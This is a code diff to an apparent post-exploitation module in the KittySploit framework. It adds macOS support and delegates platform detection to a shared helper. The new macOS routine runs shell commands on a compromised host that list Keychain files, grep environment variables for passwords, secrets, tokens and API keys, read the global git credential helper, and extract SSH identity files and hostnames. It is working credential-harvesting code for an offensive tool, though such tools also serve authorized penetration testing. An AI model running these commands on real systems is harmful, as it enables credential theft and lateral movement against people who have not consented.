@@ -4,6 +4,8 @@
 from kittysploit import *
 import re
 
+from lib.post.shell.platform_detect import detect_shell_platform
+
 
 class Module(Post):
     __info__ = {
@@ -48,9 +50,9 @@ class Module(Post):
 
     target = OptChoice(
         "auto",
-        "Target platform: auto, linux, windows",
+        "Target platform: auto, linux, windows, macos",
         False,
-        choices=["auto", "linux", "windows"],
+        choices=["auto", "linux", "windows", "macos"],
     )
     max_results = OptInteger(50, "Maximum lines to show per check", False)
 
@@ -86,20 +88,34 @@ class Module(Post):
         return 1
 
     def _detect_platform(self) -> str:
-        selected = str(self.target or "auto").strip().lower()
-        if selected in ("linux", "windows"):
-            return selected
-
-        probe = self._run_cmd("uname -s 2>/dev/null")
-        if probe and any(v in probe.lower() for v in ("linux", "darwin", "bsd")):
+        p = detect_shell_platform(self._run_cmd, str(self.target or "auto"))
+        if p == "unix":
             return "linux"
+        return p
 
-        probe = self._run_cmd("cmd /c ver")
-        if probe and ("microsoft windows" in probe.lower() or "windows" in probe.lower()):
-            return "windows"
-
-        # Default to linux-like command set to reduce false-negative command errors.
-        return "linux"
+    def _macos_checks(self) -> int:
+        findings = 0
+        limit = int(self.max_results)
+        self._print_section("macOS Credential Exposure Checks")
+        findings += self._print_matches(
+            "Keychains",
+            self._run_cmd("ls -la $HOME/Library/Keychains 2>/dev/null | head -n {n}".format(n=limit)),
+        )
+        findings += self._print_matches(
+            "Sensitive env",
+            self._run_cmd(
+                "env 2>/dev/null | grep -Ei '(pass|secret|token|api.?key)' | head -n {n}".format(n=limit)
+            ),
+        )
+        findings += self._print_matches(
+            "Git credentials helper",
+            self._run_cmd("git config --global credential.helper 2>/dev/null"),
+        )
+        findings += self._print_matches(
+            "SSH configs",
+            self._run_cmd("grep -Ei '(identityfile|hostname)' $HOME/.ssh/config 2>/dev/null | head -n {n}".format(n=limit)),
+        )
+        return findings
 
     def _linux_checks(self) -> int:
         findings = 0
@@ -206,6 +222,8 @@ class Module(Post):
 
         if platform == "windows":
             findings = self._windows_checks()
+        elif platform == "macos":
+            findings = self._macos_checks()
         else:
             findings = self._linux_checks()
 
